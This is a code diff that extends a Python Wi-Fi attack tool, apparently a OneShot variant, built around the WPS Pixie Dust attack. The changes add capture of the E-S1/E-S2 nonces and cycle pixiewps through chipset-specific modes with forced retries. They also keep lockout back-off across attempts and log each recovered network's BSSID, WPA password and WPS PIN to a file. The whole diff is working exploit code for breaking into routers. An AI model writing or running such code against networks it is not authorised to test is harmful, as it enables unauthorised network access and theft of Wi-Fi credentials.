@@ -242,6 +242,36 @@ def _get_vendor(bssid: str) -> str:
     return _OUI_VENDOR.get(key, '')
 
 
+def _check_pixiewps() -> str | None:
+    """Return the pixiewps version string, or None if not installed."""
+    try:
+        r = subprocess.run(
+            ['pixiewps', '--version'],
+            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+            encoding='utf-8', errors='replace', timeout=5)
+        first_line = (r.stdout or '').strip().splitlines()
+        return first_line[0] if first_line else 'pixiewps (version unknown)'
+    except FileNotFoundError:
+        return None
+    except Exception:
+        return 'pixiewps (installed)'
+
+
+def _check_nm_running() -> bool:
+    """Return True if NetworkManager is active and may interfere."""
+    for cmd in (
+        ['systemctl', 'is-active', '--quiet', 'NetworkManager'],
+        ['pgrep', '-x', 'NetworkManager'],
+    ):
+        try:
+            if subprocess.run(cmd, stdout=subprocess.DEVNULL,
+                              stderr=subprocess.DEVNULL, timeout=3).returncode == 0:
+                return True
+        except Exception:
+            pass
+    return False
+
+
 def isAndroid():
     return bool(hasattr(sys, 'getandroidapilevel'))
 
@@ -1269,7 +1299,9 @@ class PixiewpsData:
         self.e_hash2 = ''
         self.authkey = ''
         self.e_nonce = ''
-        self.r_nonce = ''   # Registrar Nonce from M2 — improves pixiewps on some APs
+        self.r_nonce = ''   # Registrar Nonce from M2
+        self.e_s1 = ''      # Enrollee Secret Nonce 1 (from M5) — mode-specific attacks
+        self.e_s2 = ''      # Enrollee Secret Nonce 2 (from M7)
 
     def clear(self):
         self.__init__()
@@ -1278,13 +1310,24 @@ class PixiewpsData:
         return (self.pke and self.pkr and self.e_nonce and self.authkey
                 and self.e_hash1 and self.e_hash2)
 
-    def get_pixie_cmd(self, full_range=False):
+    def get_pixie_cmd(self, full_range=False, mode=None):
+        """Build a pixiewps command string.
+
+        @mode — optional int (1=Ralink, 2=Broadcom, 3=Realtek/Ralink-2).
+                When None, pixiewps auto-selects.
+        """
         pixiecmd = "pixiewps --pke {} --pkr {} --e-hash1 {}"\
                     " --e-hash2 {} --authkey {} --e-nonce {}".format(
                     self.pke, self.pkr, self.e_hash1,
                     self.e_hash2, self.authkey, self.e_nonce)
         if self.r_nonce:
             pixiecmd += ' --r-nonce {}'.format(self.r_nonce)
+        if self.e_s1:
+            pixiecmd += ' --e-s1 {}'.format(self.e_s1)
+        if self.e_s2:
+            pixiecmd += ' --e-s2 {}'.format(self.e_s2)
+        if mode is not None:
+            pixiecmd += ' --mode {}'.format(mode)
         if full_range:
             pixiecmd += ' --force'
         return pixiecmd
@@ -1298,13 +1341,17 @@ class ConnectionStatus:
         self.essid = ''
         self.wpa_psk = ''
         self.wps_locked = False   # True when AP signals WPS-AP-SETUP-LOCKED
-        self.lock_wait = 0        # Seconds to back off on AP lockout
+        self.lock_wait = 0        # Seconds to back off on AP lockout (accumulates)
 
     def isFirstHalfValid(self):
         return self.last_m_message > 5
 
     def clear(self):
+        # Preserve exponential back-off across back-to-back connection attempts
+        # so the wait doubles correctly when the AP stays locked.
+        saved_lock_wait = self.lock_wait
         self.__init__()
+        self.lock_wait = saved_lock_wait
 
 
 class BruteforceStatus:
@@ -1517,6 +1564,18 @@ class Companion:
                     self.pixie_creds.r_nonce = val
                     if pixiemode:
                         print(p_status + ' R-Nonce: {}'.format(self.pixie_creds.r_nonce))
+            elif 'E-S1' in line and 'hexdump' in line:
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.e_s1 = val
+                    if pixiemode:
+                        print(p_status + ' E-S1: {}'.format(self.pixie_creds.e_s1))
+            elif 'E-S2' in line and 'hexdump' in line:
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.e_s2 = val
+                    if pixiemode:
+                        print(p_status + ' E-S2: {}'.format(self.pixie_creds.e_s2))
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 try:
@@ -1589,45 +1648,66 @@ class Companion:
 
     def __runPixiewps(self, showcmd=False, full_range=False):
         print(f"{info} Running Pixiewps…")
-        cmd = self.pixie_creds.get_pixie_cmd(full_range)
+        # ── Inner helper ─────────────────────────────────────────────────────
+        def _run_pixiewps(cmd, label='auto'):
+            """Run pixiewps and return (pin_str | None, might_vulnerable bool)."""
+            if showcmd or label != 'auto':
+                print(f'{info} pixiewps [{label}]:\n    {cmd}')
+            r = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
+                               stderr=sys.stdout, encoding='utf-8', errors='replace')
+            print(r.stdout)
+            pin = None
+            if r.returncode == 0:
+                for ln in r.stdout.splitlines():
+                    if '[+]' in ln and 'WPS pin' in ln:
+                        p = ln.split(':')[-1].strip()
+                        pin = p if p != '<empty>' else "''"
+                        break
+            sl = r.stdout.lower()
+            might = 'might' in sl and 'vulnerable' in sl
+            return pin, might
+
+        # ── Pass 1: standard auto-detect (no mode flag) ───────────────────────
+        cmd = self.pixie_creds.get_pixie_cmd(full_range=full_range)
         if showcmd:
-            print(cmd)
-        r = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
-                           stderr=sys.stdout, encoding='utf-8', errors='replace')
-        print(r.stdout)
-        if r.returncode == 0:
-            lines = r.stdout.splitlines()
-            for line in lines:
-                if ('[+]' in line) and ('WPS pin' in line):
-                    pin = line.split(':')[-1].strip()
-                    if pin == '<empty>':
-                        pin = "''"
+            print(f'{info} {cmd}')
+        pin, might = _run_pixiewps(cmd)
+        if pin:
+            return pin
+
+        # ── Pass 2: chipset-specific modes ────────────────────────────────────
+        # mode 3 = Realtek / Ralink-2 (most common second target after auto)
+        # mode 1 = Ralink RT2860/RT3070 (E-S1 = E-S2 = 0x00…)
+        # mode 2 = Broadcom BCM4716   (E-S1 = E-S2 = E-Nonce)
+        for mode, label in ((3, 'Realtek/Ralink-2'), (1, 'Ralink'), (2, 'Broadcom')):
+            print(f'{info} Trying chipset-specific mode {mode} ({label})…')
+            cmd_m = self.pixie_creds.get_pixie_cmd(full_range=full_range, mode=mode)
+            pin, m2 = _run_pixiewps(cmd_m, label)
+            if pin:
+                print(f'{ok} Cracked with --mode {mode} ({label})!')
+                return pin
+            might = might or m2
+
+        # ── Pass 3: --force retry across all variants ─────────────────────────
+        if might and not full_range:
+            print(f'{warn} AP /might be/ vulnerable — retrying all modes with --force …')
+            for mode_opt, label in (
+                    (None,       'auto+force'),
+                    (3,          'Realtek/Ralink-2+force'),
+                    (1,          'Ralink+force'),
+                    (2,          'Broadcom+force')):
+                cmd_f = self.pixie_creds.get_pixie_cmd(full_range=True, mode=mode_opt)
+                pin, _ = _run_pixiewps(cmd_f, label)
+                if pin:
+                    print(f'{ok} Cracked with {label}!')
                     return pin
 
-        # Detect "might be vulnerable" — AP needs --force (brute-force wider seed range).
-        # Auto-retry once with --force so the user doesn't have to know about this flag.
-        stdout_lower = r.stdout.lower()
-        might_vulnerable = ('might' in stdout_lower and 'vulnerable' in stdout_lower)
-        if might_vulnerable and not full_range:
-            print(f'{warn} AP /might be/ vulnerable — auto-retrying Pixiewps with --force …')
-            force_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
-            print(f'{info} {force_cmd}')
-            r2 = subprocess.run(force_cmd, shell=True, stdout=subprocess.PIPE,
-                                stderr=sys.stdout, encoding='utf-8', errors='replace')
-            print(r2.stdout)
-            if r2.returncode == 0:
-                for line in r2.stdout.splitlines():
-                    if ('[+]' in line) and ('WPS pin' in line):
-                        pin = line.split(':')[-1].strip()
-                        if pin == '<empty>':
-                            pin = "''"
-                        return pin
-            # Still no PIN — give the user the exact command to retry manually with fresh data
-            print(f'{warn} Pixiewps could not crack the PIN even with --force.')
-            print(f'{info} The AP\'s nonces may have changed. Re-run -K to collect fresh'
-                  f' handshake data, then try again.')
-            print(f'{info} Manual retry command (paste after fresh data collection):')
-            print(f'    {force_cmd}')
+        # ── All attempts exhausted ────────────────────────────────────────────
+        print(f'{warn} Pixiewps could not find the PIN across all modes.')
+        print(f'{info} This AP may use a strong RNG (not vulnerable) or nonce data is stale.')
+        print(f'{info} Re-run -K to collect a fresh handshake and try again.')
+        best_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
+        print(f'{info} Manual retry: {best_cmd}')
 
         return False
 
@@ -1646,9 +1726,12 @@ class Companion:
             wifi_txt = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'Wifi.txt')
             with open(wifi_txt, 'a', encoding='utf-8') as f:
                 f.write('=' * 50 + '\n')
+                if bssid:
+                    f.write(f' Wifi BSSID    : {bssid}\n')
                 f.write(f' Wifi Name     : {essid}\n')
                 f.write(f' Wifi Password : {wpa_psk}\n')
                 f.write(f' Wifi WPS PIN  : {wps_pin}\n')
+                f.write(f' Captured At   : {ts}\n')
                 f.write('=' * 50 + '\n')
             print(f"{ok} Credentials also saved to: {wifi_txt}")
         except Exception:
@@ -1738,7 +1821,19 @@ class Companion:
             print(self._explain_wpas_not_ok_status(cmd, r))
             return False
 
+        conn_timeout = getattr(globals().get('args'), 'timeout', None) or 30
+        deadline = time.time() + conn_timeout
         while True:
+            if time.time() > deadline:
+                print(f'{warn} WPS exchange timed out after {conn_timeout}s — '
+                      f'AP may be unreachable or actively rate-limiting connections.')
+                self.connection_status.status = 'WPS_FAIL'
+                break
+            # Use select() to avoid blocking on readline() past the deadline.
+            # 1-second poll interval keeps CPU idle while still catching the timeout.
+            ready, _, _ = _select.select([self.wpas.stdout], [], [], 1.0)
+            if not ready:
+                continue
             res = self.__handle_wpas(pixiemode=pixiemode, pbc_mode=pbc_mode, verbose=verbose)
             if not res:
                 break
@@ -1770,6 +1865,21 @@ class Companion:
             elif not pbc_mode:
                 # If not pixiemode, ask user to select a pin from the list
                 pin = self.__prompt_wpspin(bssid) or '12345670'
+        # Show target vendor info before attempting any connection
+        if bssid and not pbc_mode:
+            vendor = _get_vendor(bssid)
+            vstr = f' ({vendor})' if vendor else ''
+            print(f'{info} Target: {bssid}{vstr}')
+
+        # Ensure pixiewps is installed before starting Pixie Dust
+        if pixiemode and not pbc_mode:
+            pxps_ver = _check_pixiewps()
+            if pxps_ver is None:
+                print(f'{err} pixiewps not found — install with: apt install pixiewps')
+                print(f'{info} Pixie Dust cannot proceed without pixiewps. Skipping.')
+                return False
+            print(f'{info} Using {pxps_ver}')
+
         if pbc_mode:
             self.__wps_connection(bssid, pbc_mode=pbc_mode)
             bssid = self.connection_status.bssid
@@ -2445,6 +2555,13 @@ if __name__ == '__main__':
         action='store_true',
         help='Verbose output'
         )
+    parser.add_argument(
+        '--timeout',
+        type=int,
+        default=30,
+        metavar='<seconds>',
+        help='Per-connection WPS handshake timeout in seconds [30]'
+    )
 
     args = parser.parse_args()
 
@@ -2463,6 +2580,13 @@ if __name__ == '__main__':
 
     if not ifaceUp(args.interface):
         die('Unable to up interface "{}"'.format(args.interface))
+
+    # Warn if NetworkManager may grab the interface mid-session
+    if _check_nm_running():
+        print(f'{warn} NetworkManager is running and may interfere with wpa_supplicant.')
+        print(f'{info} To prevent conflicts: sudo systemctl stop NetworkManager')
+        print(f'{info} Or mark the interface unmanaged in /etc/NetworkManager/NetworkManager.conf')
+        print()
 
     while True:
         android_network = AndroidNetwork()
